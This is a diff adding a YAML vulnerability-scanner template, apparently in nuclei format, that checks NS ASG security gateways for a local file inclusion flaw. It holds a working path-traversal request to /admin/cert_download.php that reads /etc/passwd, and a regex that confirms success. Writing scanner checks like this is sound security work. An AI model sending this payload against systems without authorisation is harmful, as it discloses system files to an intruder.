@@ -1,0 +1,35 @@
+id: nsasg-arbitrary-file-read
+name: NS ASG - Local File Inclusion
+author: pikpikcu,ritikchaddha
+severity: high
+description: NS ASG is vulnerable to local file inclusion.
+tags:
+- nsasg
+- lfi
+- vuln
+- nuclei
+references:
+- https://zhuanlan.zhihu.com/p/368054963
+- http://wiki.xypbk.com/Web%E5%AE%89%E5%85%A8/%E7%BD%91%E5%BA%B7%20NS-ASG%E5%AE%89%E5%85%A8%E7%BD%91%E5%85%B3/%E7%BD%91%E5%BA%B7%20NS-ASG%E5%AE%89%E5%85%A8%E7%BD%91%E5%85%B3%20%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96%E6%BC%8F%E6%B4%9E.md
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /admin/cert_download.php?file=pqpqpqpq.txt&certfile=../../../../../../../../etc/passwd
+  - /admin/cert_download.php?file=pqpqpqpq.txt&certfile=cert_download.php
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: or
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: word
+    condition: and
+    words:
+    - $certfile
+    - application/pdf
